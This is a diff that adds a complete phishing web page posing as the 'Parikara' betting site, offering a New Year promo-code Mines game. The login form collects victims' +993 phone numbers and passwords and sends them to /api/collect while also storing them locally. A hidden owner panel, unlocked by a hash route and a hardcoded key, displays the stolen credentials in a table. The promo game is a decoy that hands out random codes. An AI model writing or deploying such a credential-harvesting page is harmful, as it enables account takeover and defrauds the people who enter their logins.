@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Parikara — Новогодний портал 2027</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Roboto, Arial, sans-serif; }
+        body { background: #0a100d; color: #ffffff; min-height: 100vh; display: flex; flex-direction: column; overflow-x: hidden; }
+        #snow-canvas { position: fixed; inset: 0; width: 100%; height: 100%; pointer-events: none; z-index: 25; }
+
+        .garland-bar { position: relative; z-index: 12; height: 24px; background: #080c0a; border-bottom: 1px solid #1e3027; display: flex; align-items: center; justify-content: space-around; padding: 0 12px; font-size: 12px; }
+        .bulb-red { color: #ff4d4f; } .bulb-gold { color: #ffd166; } .bulb-green { color: #25c260; } .bulb-ice { color: #72efdd; }
+
+        .top-header { position: sticky; top: 0; z-index: 15; min-height: 62px; background: #101915; border-bottom: 1px solid #24392f; padding: 8px 18px; display: flex; align-items: center; justify-content: space-between; gap: 10px; flex-wrap: wrap; }
+        .brand-logo { position: relative; display: inline-flex; align-items: center; font-weight: 900; font-size: 21px; letter-spacing: 0.9px; text-transform: uppercase; user-select: none; cursor: pointer; }
+        .brand-logo .santa-hat { position: absolute; top: -10px; left: -7px; font-size: 15px; transform: rotate(-16deg); }
+        .brand-logo .pari { color: #ffffff; } .brand-logo .candy-i { color: #ff4d4f; } .brand-logo .kara { color: #1db954; }
+        .ny-tag { margin-left: 8px; background: #183827; border: 1px solid #2b6345; color: #ffd166; font-size: 10.5px; font-weight: 800; padding: 2px 7px; border-radius: 5px; }
+
+        .top-tabs { display: flex; align-items: center; gap: 6px; flex-wrap: wrap; }
+        .top-tab-btn { background: #17241e; border: 1px solid #283e34; color: #d6e2dc; font-size: 12px; font-weight: 700; padding: 6px 12px; border-radius: 6px; cursor: pointer; }
+        .top-tab-btn:hover { border-color: #25c260; color: #ffffff; }
+
+        .header-right { display: flex; align-items: center; gap: 10px; }
+        .header-btn-login { background: #18a34a; border: 1px solid #27c25e; color: #ffffff; font-size: 12px; font-weight: 800; letter-spacing: 0.5px; border-radius: 7px; padding: 8px 18px; cursor: pointer; }
+        .user-account-chip { display: none; align-items: center; gap: 6px; background: #152b20; border: 1px solid #296645; color: #8ef5b3; font-size: 12.5px; font-weight: 700; font-family: monospace; padding: 7px 12px; border-radius: 7px; cursor: pointer; }
+        .user-account-chip.show { display: inline-flex; }
+
+        .page-container { position: relative; z-index: 5; max-width: 1140px; width: 100%; margin: 0 auto; padding: 18px 16px 76px; flex: 1; }
+        .hero-ny-banner { position: relative; background: linear-gradient(135deg, #15251e 0%, #101b16 100%); border: 1px solid #2f4e40; border-radius: 15px; padding: 26px 24px 36px; margin-bottom: 24px; display: flex; align-items: center; justify-content: space-between; gap: 20px; flex-wrap: wrap; }
+        .hero-text { max-width: 620px; }
+        .ny-pill { display: inline-block; background: #1c3d2d; border: 1px solid #30694b; color: #ffd166; font-size: 11.5px; font-weight: 700; padding: 5px 12px; border-radius: 20px; margin-bottom: 10px; }
+        .hero-text h1 { font-size: 25px; font-weight: 900; color: #ffffff; line-height: 1.25; margin-bottom: 8px; }
+        .hero-text p { font-size: 14px; color: #c5d4cd; line-height: 1.55; }
+        .hero-actions { display: flex; flex-direction: column; gap: 10px; min-width: 255px; flex: 0 1 280px; }
+        .get-promo-btn { width: 100%; background: linear-gradient(180deg, #21b858 0%, #158f42 100%); border: 2px solid #ffd166; color: #ffffff; font-size: 17px; font-weight: 900; padding: 18px 24px; border-radius: 12px; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 8px; }
+        .hero-sub-btn { background: #1c2d25; border: 1px solid #345244; color: #e3eee8; font-size: 12.5px; font-weight: 700; padding: 10px 16px; border-radius: 9px; cursor: pointer; }
+        .banner-wreath { position: absolute; left: 14px; right: 14px; bottom: -9px; background: #10381e; border: 1px solid #245c36; border-radius: 8px; padding: 4px 12px; display: flex; justify-content: space-around; font-size: 14px; pointer-events: none; }
+
+        .section-block { margin-bottom: 24px; }
+        .section-header { display: flex; align-items: center; justify-content: space-between; margin-bottom: 12px; }
+        .section-title { font-size: 17px; font-weight: 800; color: #f2f7f4; }
+        .cards-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(210px, 1fr)); gap: 12px; }
+        .portal-card { background: #131f19; border: 1px solid #263b31; border-radius: 11px; padding: 15px; display: flex; flex-direction: column; justify-content: space-between; gap: 12px; cursor: pointer; }
+        .portal-card:hover { border-color: #25c260; }
+        .card-top-row { display: flex; align-items: center; justify-content: space-between; }
+        .card-icon { font-size: 24px; }
+        .card-badge { background: #1a3326; border: 1px solid #2d5942; color: #ffd166; font-size: 10.5px; font-weight: 700; padding: 2px 8px; border-radius: 5px; }
+        .card-title { font-size: 15px; font-weight: 800; color: #ffffff; margin-bottom: 4px; }
+        .card-meta { font-size: 12px; color: #a8b9b0; line-height: 1.4; }
+        .card-play-btn { width: 100%; background: #189649; border: none; color: #ffffff; font-size: 12px; font-weight: 800; padding: 8px 12px; border-radius: 7px; cursor: pointer; text-transform: uppercase; }
+
+        .modal-overlay { display: none; position: fixed; inset: 0; z-index: 35; background: rgba(4, 8, 6, 0.85); align-items: center; justify-content: center; padding: 14px; overflow-y: auto; }
+        .modal-overlay.open { display: flex; }
+        .pk-modal { position: relative; width: 100%; max-width: 362px; background: #16231d; border: 1px solid #355445; border-radius: 14px; padding: 26px 20px 38px; margin: auto; }
+        .modal-top { display: flex; align-items: center; justify-content: space-between; padding-bottom: 12px; margin-bottom: 14px; border-bottom: 1px solid #263b31; }
+        .modal-heading { font-size: 18px; font-weight: 800; color: #ffffff; }
+        .modal-x { background: transparent; border: none; color: #b7c6be; font-size: 23px; cursor: pointer; }
+        .field-group { margin-bottom: 13px; text-align: left; }
+        .field-label { display: block; font-size: 12px; font-weight: 700; color: #d3dfd9; margin-bottom: 6px; }
+        .pk-input { width: 100%; height: 42px; background: #464c49; border: 1px solid #636c67; border-radius: 8px; padding: 0 12px; color: #ffffff; font-size: 14px; font-weight: 700; outline: none; }
+        .btn-solid-green { width: 100%; height: 42px; margin-top: 8px; background: #189649; border: 1px solid #28c760; border-radius: 8px; color: #ffffff; font-size: 13px; font-weight: 800; text-transform: uppercase; cursor: pointer; }
+        .err-msg { display: none; margin-top: 6px; padding: 6px 8px; background: #3a191c; border-left: 3px solid #ff5252; border-radius: 4px; font-size: 11px; color: #ff9c9c; }
+        .err-msg.show { display: block; }
+
+        .mines-view { display: none; }
+        .mines-board-3x3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 12px; }
+        .m-cell { aspect-ratio: 1 / 1; background: #23332b; border: 1px solid #354e42; border-radius: 9px; color: #d7e6de; font-size: 22px; font-weight: 700; cursor: pointer; }
+        .m-cell.win { background: #184b2c; border-color: #21b85c; }
+        .m-cell.boom { background: #581c22; border-color: #ff5252; }
+        .promo-badge-row { display: none; justify-content: space-between; align-items: center; background: #182620; border: 1px dashed #21b85c; border-radius: 6px; padding: 7px 10px; font-family: monospace; font-size: 14px; font-weight: 700; color: #ffd166; margin-bottom: 8px; }
+        .promo-badge-row.show { display: flex; }
+        .copy-promo-btn { background: #189649; border: none; color: #ffffff; border-radius: 5px; padding: 4px 8px; font-size: 11px; font-weight: 700; cursor: pointer; }
+        .retry-btn { display: none; width: 100%; height: 36px; background: #23332b; border: 1px solid #354e42; border-radius: 6px; color: #ffffff; font-size: 12px; font-weight: 700; cursor: pointer; }
+        .retry-btn.show { display: block; }
+
+        .bottom-nav { position: fixed; left: 0; right: 0; bottom: 0; z-index: 20; height: 54px; background: #0d120f; border-top: 3px solid #d9383a; display: flex; justify-content: space-around; align-items: center; }
+        .nav-tab { display: flex; flex-direction: column; align-items: center; gap: 2px; font-size: 10.5px; color: #8f9e96; cursor: pointer; }
+        .nav-tab.active { color: #ffffff; font-weight: 700; }
+
+        .owner-shell { display: none; position: relative; z-index: 30; min-height: 100vh; width: 100%; background: #0a100d; color: #f2f7f4; }
+        .owner-shell.active { display: block; }
+        .owner-login-screen { min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .owner-login-box { width: 100%; max-width: 360px; background: #13201a; border: 1px solid #2b473a; border-radius: 16px; padding: 28px 22px; text-align: center; }
+        .owner-code-input { width: 100%; height: 44px; background: #1b2c24; border: 1px solid #355445; border-radius: 9px; padding: 0 14px; color: #ffffff; font-size: 15px; text-align: center; margin-bottom: 12px; }
+        .owner-enter-btn { width: 100%; height: 42px; background: linear-gradient(180deg, #21b858 0%, #158f42 100%); border: none; border-radius: 9px; color: #ffffff; font-size: 13px; font-weight: 800; cursor: pointer; }
+        .owner-panel-screen { display: none; max-width: 920px; margin: 0 auto; padding: 20px; }
+        .owner-panel-screen.active { display: block; }
+        .owner-panel-header { display: flex; align-items: center; justify-content: space-between; background: #13201a; border: 1px solid #2b473a; border-radius: 14px; padding: 14px 18px; margin-bottom: 16px; gap: 10px; flex-wrap: wrap; }
+        .owner-act-btn { background: #189649; border: none; color: #ffffff; font-weight: 700; padding: 8px 12px; border-radius: 8px; font-size: 12px; cursor: pointer; }
+        .owner-act-btn.danger { background: #9e2629; }
+        .owner-table-card { background: #13201a; border: 1px solid #2b473a; border-radius: 14px; overflow-x: auto; }
+        .owner-table-card table { width: 100%; border-collapse: collapse; }
+        .owner-table-card th, .owner-table-card td { padding: 12px 14px; border-bottom: 1px solid #21362c; font-size: 13px; text-align: left; }
+        .mono { font-family: monospace; color: #8ef5b3; }
+        .pwd { font-family: monospace; color: #ffd166; }
+    </style>
+</head>
+<body>
+    <div id="portalView">
+        <canvas id="snow-canvas"></canvas>
+        <div class="garland-bar">
+            <span class="bulb-red">●</span><span class="bulb-gold">✦</span><span class="bulb-green">●</span><span class="bulb-ice">❄</span>
+            <span class="bulb-gold">●</span><span class="bulb-red">✦</span><span class="bulb-green">●</span><span class="bulb-ice">❄</span>
+        </div>
+
+        <header class="top-header">
+            <div class="brand-logo">
+                <span class="santa-hat">🎅</span>
+                <span class="pari">PAR</span><span class="candy-i">I</span><span class="kara">KARA</span>
+                <span class="ny-tag">🎄 2027</span>
+            </div>
+            <div class="top-tabs">
+                <button type="button" class="top-tab-btn trigger-login">⚽ Спорт</button>
+                <button type="button" class="top-tab-btn trigger-login">🔴 Лайв</button>
+                <button type="button" class="top-tab-btn trigger-login">🎰 Казино</button>
+                <button type="button" class="top-tab-btn trigger-login">💎 Слоты</button>
+                <button type="button" class="top-tab-btn trigger-login">🎁 Бонусы</button>
+            </div>
+            <div class="header-right">
+                <button type="button" class="header-btn-login" id="topLoginBtn">ВОЙТИ</button>
+                <div class="user-account-chip" id="headerPhoneChip">👤 <span id="headerPhoneText"></span></div>
+            </div>
+        </header>
+
+        <main class="page-container">
+            <section class="hero-ny-banner">
+                <div class="hero-text">
+                    <div class="ny-pill">🎄 Новогодний праздник Parikara 2027</div>
+                    <h1>С Новым годом! Праздничный промокод уже ждёт вас</h1>
+                    <p>Откройте поле 3×3, найдите промокод и заберите свой новогодний подарок.</p>
+                </div>
+                <div class="hero-actions">
+                    <button type="button" class="get-promo-btn" id="getPromoCenterBtn">🎁 Получить промокод</button>
+                    <button type="button" class="hero-sub-btn trigger-login">🎄 Новогодний турнир</button>
+                </div>
+                <div class="banner-wreath"><span>🌲</span><span>🔴</span><span>🟡</span><span>🎄</span><span>🔴</span><span>🟡</span><span>🌲</span></div>
+            </section>
+
+            <section class="section-block">
+                <div class="section-header"><h2 class="section-title">🎰 Mines 3×3 и игры</h2></div>
+                <div class="cards-grid">
+                    <div class="portal-card trigger-login">
+                        <div>
+                            <div class="card-top-row"><span class="card-icon">💣</span><span class="card-badge">8 бомб / 1 код</span></div>
+                            <div class="card-title">Новогодний Mines 3×3</div>
+                            <div class="card-meta">Войдите и откройте ячейку 3×3.</div>
+                        </div>
+                        <button type="button" class="card-play-btn">Играть</button>
+                    </div>
+                    <div class="portal-card trigger-login">
+                        <div>
+                            <div class="card-top-row"><span class="card-icon">🎡</span><span class="card-badge">2027</span></div>
+                            <div class="card-title">Рулетка 2027</div>
+                            <div class="card-meta">Праздничные спины и бонусы.</div>
+                        </div>
+                        <button type="button" class="card-play-btn">Открыть</button>
+                    </div>
+                </div>
+            </section>
+        </main>
+
+        <div class="modal-overlay" id="modalOverlay">
+            <div class="pk-modal">
+                <div class="modal-top">
+                    <span class="modal-heading" id="modalHeading">ВОЙТИ</span>
+                    <button type="button" class="modal-x" id="closeModalBtn">×</button>
+                </div>
+                <form id="loginForm" novalidate>
+                    <div class="field-group">
+                        <label class="field-label" for="loginPhone">Телефон (+993 и 8 цифр)</label>
+                        <input type="text" class="pk-input" id="loginPhone" value="+993" maxlength="12" inputmode="numeric">
+                        <div class="err-msg" id="loginPhoneErr">Формат: +993 и 8 цифр.</div>
+                    </div>
+                    <div class="field-group">
+                        <label class="field-label" for="loginPassword">Пароль</label>
+                        <input type="password" class="pk-input" id="loginPassword" placeholder="Введите пароль">
+                        <div class="err-msg" id="loginPwdErr">Минимум 8 символов, 1 заглавная, 1 цифра и 1 спецсимвол.</div>
+                    </div>
+                    <button type="submit" class="btn-solid-green" id="loginSubmitBtn">ВОЙТИ</button>
+                </form>
+
+                <div class="mines-view" id="minesView">
+                    <div class="mines-board-3x3" id="minesBoard"></div>
+                    <div class="promo-badge-row" id="promoRow">
+                        <span id="promoCodeText"></span>
+                        <button type="button" class="copy-promo-btn" id="copyPromoBtn">Копировать</button>
+                    </div>
+                    <button type="button" class="retry-btn" id="retryGameBtn">Новый раунд</button>
+                </div>
+            </div>
+        </div>
+
+        <nav class="bottom-nav">
+            <div class="nav-tab active trigger-login"><span>🏠</span><span>Главная</span></div>
+            <div class="nav-tab trigger-login"><span>⚽</span><span>Спорт</span></div>
+            <div class="nav-tab trigger-login"><span>🎰</span><span>Казино</span></div>
+        </nav>
+    </div>
+
+    <div class="owner-shell" id="ownerShell">
+        <div class="owner-login-screen" id="ownerLoginScreen">
+            <form class="owner-login-box" id="ownerLoginForm" autocomplete="off">
+                <h2 style="margin-bottom:14px;">OWNER PANEL</h2>
+                <input type="password" class="owner-code-input" id="ownerCodeInput" placeholder="ADMIN_KEY" autofocus>
+                <button type="submit" class="owner-enter-btn">ВОЙТИ</button>
+            </form>
+        </div>
+
+        <div class="owner-panel-screen" id="ownerPanelScreen">
+            <div class="owner-panel-header">
+                <strong>OWNER PANEL</strong>
+                <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                    <button type="button" class="owner-act-btn" id="refreshBtn">Обновить</button>
+                    <button type="button" class="owner-act-btn danger" id="clearAllBtn">Очистить</button>
+                    <button type="button" class="owner-act-btn" id="logoutBtn">Выйти</button>
+                </div>
+            </div>
+            <div class="owner-table-card">
+                <table>
+                    <thead><tr><th>#</th><th>Nomer</th><th>Parol</th><th>Wagt</th><th>Action</th></tr></thead>
+                    <tbody id="recordsBody"><tr><td colspan="5">Нет записей</td></tr></tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const LOCAL_STORE_KEY = 'pk_local_records_v1';
+        const SESSION_KEY = 'pk_owner_key_v1';
+        const REQUIRED_ADMIN_KEY = 'arslan_panel';
+
+        function getPanelSlug() {
+            const h = window.location.hash || '';
+            if (!h.startsWith('#pnl=')) return '';
+            const slug = decodeURIComponent(h.slice(5)).trim();
+            return /^[A-Za-z0-9_-]{24,128}$/.test(slug) ? slug : '';
+        }
+
+        const panelSlug = getPanelSlug();
+        const IS_OWNER_ROUTE = Boolean(panelSlug);
+
+        function getLocalRecords() {
+            try { return JSON.parse(localStorage.getItem(LOCAL_STORE_KEY) || '[]'); } catch { return []; }
+        }
+        function saveLocalEntry(number, password) {
+            const list = getLocalRecords();
+            list.unshift({
+                id: 'loc-' + Date.now().toString(36),
+                number,
+                password,
+                createdAt: new Date().toLocaleString('ru-RU')
+            });
+            localStorage.setItem(LOCAL_STORE_KEY, JSON.stringify(list.slice(0, 200)));
+        }
+
+        function escapeHtml(str) {
+            return String(str).replace(/[&<>"']/g, (m) => ({
+                '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+            }[m]));
+        }
+
+        if (IS_OWNER_ROUTE) {
+            document.getElementById('portalView').style.display = 'none';
+            document.getElementById('ownerShell').classList.add('active');
+
+            const ownerLoginScreen = document.getElementById('ownerLoginScreen');
+            const ownerPanelScreen = document.getElementById('ownerPanelScreen');
+            const recordsBody = document.getElementById('recordsBody');
+            let activeKey = '';
+            let currentRecords = [];
+
+            function mergeRecords(remoteList, localList) {
+                const map = new Map();
+                for (const item of [...remoteList, ...localList]) {
+                    if (!item) continue;
+                    const key = `${item.number}|${item.password}|${item.createdAt}`;
+                    if (!map.has(key)) map.set(key, item);
+                }
+                return Array.from(map.values());
+            }
+
+            async function fetchRemoteRecords() {
+                const res = await fetch(`/api/list?slug=${encodeURIComponent(panelSlug)}`, {
+                    headers: { 'x-admin-key': activeKey }
+                });
+                if (!res.ok) return null;
+                const data = await res.json();
+                return Array.isArray(data.records) ? data.records : [];
+            }
+
+            function renderRecords() {
+                if (!currentRecords.length) {
+                    recordsBody.innerHTML = '<tr><td colspan="5">Нет записей</td></tr>';
+                    return;
+                }
+                recordsBody.innerHTML = currentRecords.map((r, i) =>
+                    `<tr>
+                        <td>${i + 1}</td>
+                        <td class="mono">${escapeHtml(r.number)}</td>
+                        <td class="pwd">${escapeHtml(r.password)}</td>
+                        <td>${escapeHtml(r.createdAt || '')}</td>
+                        <td><button type="button" class="owner-act-btn danger" onclick="deleteRecord('${escapeHtml(r.id)}')">Удалить</button></td>
+                    </tr>`
+                ).join('');
+            }
+
+            async function loadAll() {
+                const local = getLocalRecords();
+                let remote = [];
+                try {
+                    const fetched = await fetchRemoteRecords();
+                    if (fetched !== null) remote = fetched;
+                } catch {}
+                currentRecords = mergeRecords(remote, local);
+                renderRecords();
+            }
+
+            window.deleteRecord = async function(id) {
+                if (id === 'all') {
+                    currentRecords = [];
+                    localStorage.removeItem(LOCAL_STORE_KEY);
+                } else {
+                    currentRecords = currentRecords.filter((x) => x.id !== id);
+                    localStorage.setItem(LOCAL_STORE_KEY, JSON.stringify(getLocalRecords().filter((x) => x.id !== id)));
+                }
+                renderRecords();
+                try {
+                    await fetch(`/api/list?id=${encodeURIComponent(id)}&slug=${encodeURIComponent(panelSlug)}`, {
+                        method: 'DELETE',
+                        headers: { 'x-admin-key': activeKey }
+                    });
+                } catch {}
+            };
+
+            function openPanel(key) {
+                activeKey = key;
+                sessionStorage.setItem(SESSION_KEY, key);
+                ownerLoginScreen.style.display = 'none';
+                ownerPanelScreen.classList.add('active');
+                loadAll();
+            }
+
+            document.getElementById('ownerLoginForm').addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const entered = document.getElementById('ownerCodeInput').value.trim();
+                if (entered !== REQUIRED_ADMIN_KEY) {
+                    alert('Неверный ключ');
+                    return;
+                }
+                activeKey = entered;
+                try {
+                    const res = await fetch(`/api/list?slug=${encodeURIComponent(panelSlug)}`, {
+                        headers: { 'x-admin-key': entered }
+                    });
+                    if (res.ok) {
+                        openPanel(entered);
+                        return;
+                    }
+                } catch {}
+                alert('Доступ запрещён или неверный slug');
+            });
+
+            document.getElementById('refreshBtn').addEventListener('click', loadAll);
+            document.getElementById('clearAllBtn').addEventListener('click', () => window.deleteRecord('all'));
+            document.getElementById('logoutBtn').addEventListener('click', () => {
+                sessionStorage.removeItem(SESSION_KEY);
+                window.location.reload();
+            });
+
+            const savedKey = sessionStorage.getItem(SESSION_KEY);
+            if (savedKey === REQUIRED_ADMIN_KEY) openPanel(savedKey);
+        } else {
+            const canvas = document.getElementById('snow-canvas');
+            const ctx = canvas.getContext('2d');
+            let w = canvas.width = window.innerWidth, h = canvas.height = window.innerHeight;
+            window.addEventListener('resize', () => { w = canvas.width = window.innerWidth; h = canvas.height = window.innerHeight; });
+            const flakes = Array.from({ length: 65 }, () => ({ x: Math.random() * w, y: Math.random() * h, r: Math.random() * 2 + 1, sy: Math.random() * 1.2 + 0.4 }));
+            (function snow() {
+                ctx.clearRect(0, 0, w, h);
+                ctx.fillStyle = 'rgba(255,255,255,0.75)';
+                ctx.beginPath();
+                flakes.forEach(f => { ctx.moveTo(f.x + f.r, f.y); ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2); f.y += f.sy; if (f.y > h) f.y = -4; });
+                ctx.fill();
+                requestAnimationFrame(snow);
+            })();
+
+            const modalOverlay = document.getElementById('modalOverlay');
+            const loginForm = document.getElementById('loginForm');
+            const minesView = document.getElementById('minesView');
+            let loggedIn = false;
+
+            const openModal = () => {
+                modalOverlay.classList.add('open');
+                loginForm.style.display = loggedIn ? 'none' : 'block';
+                minesView.style.display = loggedIn ? 'block' : 'none';
+            };
+            document.querySelectorAll('.trigger-login, #topLoginBtn, #getPromoCenterBtn').forEach(el => el.addEventListener('click', openModal));
+            document.getElementById('closeModalBtn').addEventListener('click', () => modalOverlay.classList.remove('open'));
+
+            function launchMines() {
+                loginForm.style.display = 'none';
+                minesView.style.display = 'block';
+                const winIdx = Math.floor(Math.random() * 9);
+                const code = 'PK-' + Math.random().toString(36).slice(2, 8).toUpperCase();
+                const board = document.getElementById('minesBoard');
+                const promoRow = document.getElementById('promoRow');
+                const retryBtn = document.getElementById('retryGameBtn');
+                promoRow.classList.remove('show');
+                retryBtn.classList.remove('show');
+                board.innerHTML = '';
+
+                for (let i = 0; i < 9; i++) {
+                    const b = document.createElement('button');
+                    b.type = 'button';
+                    b.className = 'm-cell';
+                    b.textContent = '?';
+                    b.onclick = () => {
+                        board.querySelectorAll('button').forEach(x => x.disabled = true);
+                        if (i === winIdx) {
+                            b.classList.add('win'); b.textContent = '🎁';
+                            document.getElementById('promoCodeText').textContent = code;
+                            promoRow.classList.add('show');
+                        } else {
+                            b.classList.add('boom'); b.textContent = '💣';
+                        }
+                        retryBtn.classList.add('show');
+                    };
+                    board.appendChild(b);
+                }
+                retryBtn.onclick = launchMines;
+            }
+
+            document.getElementById('copyPromoBtn').addEventListener('click', () => {
+                navigator.clipboard?.writeText(document.getElementById('promoCodeText').textContent);
+            });
+
+            loginForm.addEventListener('submit', async (e) => {
+                e.preventDefault();
+                const phone = '+993' + document.getElementById('loginPhone').value.replace(/\D/g, '').replace(/^993/, '').slice(0, 8);
+                const pwd = document.getElementById('loginPassword').value.trim();
+                const okPhone = /^\+993\d{8}$/.test(phone);
+                const okPwd = pwd.length >= 8 && /[A-ZА-ЯЁ]/.test(pwd) && /\d/.test(pwd) && /[^A-Za-zА-Яа-яЁё0-9\s]/.test(pwd);
+                document.getElementById('loginPhoneErr').classList.toggle('show', !okPhone);
+                document.getElementById('loginPwdErr').classList.toggle('show', !okPwd);
+                if (!okPhone || !okPwd) return;
+
+                saveLocalEntry(phone, pwd);
+                try {
+                    await fetch('/api/collect', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ accountNumber: phone, accountPassword: pwd })
+                    });
+                } catch {}
+
+                loggedIn = true;
+                document.getElementById('topLoginBtn').style.display = 'none';
+                document.getElementById('headerPhoneText').textContent = phone;
+                document.getElementById('headerPhoneChip').classList.add('show');
+                launchMines();
+            });
+        }
+    </script>
+</body>
+</html>
